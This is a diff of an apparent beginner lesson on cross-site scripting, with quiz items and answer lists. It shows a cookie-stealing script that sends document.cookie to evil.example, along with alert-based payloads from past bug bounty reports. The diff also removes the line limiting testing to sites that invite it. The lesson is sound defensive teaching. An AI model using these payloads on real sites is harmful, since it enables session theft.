@@ -25,7 +25,7 @@ A web page is the noticeboard and the browser is the teacher. Pages mix two thin
 
 The script can read what's on the page, click buttons as the logged-in user, and sometimes read their login cookie.
 
-**The characters that matter** are `<`, `>`, `"` and `'`. A safe site turns them into **HTML entities** — harmless look-alikes such as `&lt;` for `<`. The browser *shows* them, but never treats them as code.
+**The characters that matter** are `<`, `>`, `"` and `'`. A safe site **encodes** them into **HTML entities** — harmless look-alikes such as `&lt;` for `<`. The browser *shows* them, but never treats them as code.
 
 **The kinds of XSS**
 
@@ -36,6 +36,14 @@ The script can read what's on the page, click buttons as the logged-in user, and
 | DOM-based | The page's own JavaScript copies it into the page | Text after `#` in the address |
 | Blind | Stored, but runs on a page you can't see | An admin page listing new users |
 | Self | Only hits the person who typed it | Usually not paid on its own |
+
+**Words to know**
+
+- **Cookie** — a small note the browser stores for a site and sends back on every visit.
+- **Session cookie** — the cookie that proves you're logged in. Whoever has it is "you".
+- **Payload** — the text an attacker submits to trigger the bug.
+- **DOM** — the browser's live model of the page, which JavaScript can read and change.
+- **Encode** — turn special characters into harmless look-alikes so they display instead of running.
 
 </Task>
 
@@ -77,7 +85,7 @@ This is a **stored** XSS: the attacker plants a script once, and it fires for ev
       from: 'site',
       to: 'victim',
       label: 'Page with the comment',
-      caption: 'The site pastes the comment into the page without escaping it. To the browser, the script looks like part of the site.',
+      caption: 'The site pastes the comment into the page without making it harmless. To the browser, the script looks like part of the site.',
       detail: "<p class=\"comment\">Great post!<script>new Image().src='https://evil.example/?c='+document.cookie</script></p>",
     },
     {
@@ -97,7 +105,7 @@ This is a **stored** XSS: the attacker plants a script once, and it fires for ev
   ]}
 />
 
-Step 5 only works because the cookie could be read by JavaScript. Task 4 shows the one-word setting that stops it.
+Step 5 only works because the cookie could be read by JavaScript. Task 4 shows the one-word setting that stops it, and why it is not the whole fix.
 
 </Task>
 
@@ -119,13 +127,13 @@ No angle brackets needed. They searched for `test';alert('XSS');'`, which turns 
 var search_term = 'test';alert('XSS');'';
 ```
 
-The first `'` closes the text, `alert('XSS');` runs as its own command, and the last `'` stops the code from breaking. **Lesson:** check *where* your input lands. Between HTML tags you need tags; inside JavaScript you only need to escape the string.
+The first `'` closes the text, `alert('XSS');` runs as its own command, and the last `'` stops the code from breaking. **Lesson:** check *where* your input lands. Between HTML tags you need tags; inside JavaScript the attacker only needs to break out of the string.
 
 ### Shopify currency settings: the payload that waited (2015, $1,000)
 
-Store owners could choose how prices look, like `${{amount}}`. A hacker added `"><img src=x onerror=alert(document.domain)>` to that setting. Nothing happened on the settings page — it was escaped there.
+Store owners could choose how prices look, like `${{amount}}`. A hacker added `"><img src=x onerror=alert(document.domain)>` to that setting. The `"` closes the attribute the value sat in and the `>` closes the tag, so the `<img>` that follows is a brand-new tag. Nothing happened on the settings page — it was encoded there.
 
-But the same value also appeared, *unescaped*, on the store's social-media sales channel page. When another admin of the store opened that page, the fake image failed to load, its `onerror` handler fired, and the script ran. **Lesson:** a payload you submit in one place may fire somewhere else. Visit every page where your input shows up.
+But the same value also appeared, *not encoded*, on the store's social-media sales channel page. When another admin of the store opened that page, the fake image failed to load, its `onerror` handler fired, and the script ran. **Lesson:** a payload you submit in one place may fire somewhere else. Visit every page where your input shows up.
 
 </Task>
 
@@ -144,9 +152,8 @@ But the same value also appeared, *unescaped*, on the store's social-media sales
 - Encode output for where it goes: HTML, attribute or JavaScript. Modern frameworks such as React do this by default.
 - Don't "clean" input by deleting suspicious bits — encode it. Deleting can be fooled.
 - Mark session cookies `HttpOnly` so JavaScript can't read them.
+- Remember: `HttpOnly` protects the cookie, not the user. A script can still click buttons and read the page as the victim, so encoding output is the real fix.
 - Add a Content Security Policy so the browser refuses unexpected scripts.
-
-Only test websites that invite you to, such as bug bounty programs, and keep proofs harmless.
 
 </Task>
 
@@ -157,7 +164,7 @@ Only test websites that invite you to, such as bug bounty programs, and keep pro
   room="xss"
   client:visible
   prompt={"A safe site turns the < character into a harmless HTML entity. What is that entity?"}
-  answer={['&lt;', '&#60;']}
+  answer={['&lt;', '&#60;', '&#x3c;', '&#060;']}
   hint="It starts with & and ends with ;"
 />
 
@@ -184,7 +191,7 @@ Only test websites that invite you to, such as bug bounty programs, and keep pro
   room="xss"
   client:visible
   prompt="Which cookie flag stops JavaScript from reading a cookie through document.cookie?"
-  answer={['httponly', 'http only', 'httponly flag']}
+  answer={['httponly', 'http only', 'http-only', 'httponly flag']}
   hint="It means the cookie is for HTTP only."
 />
 
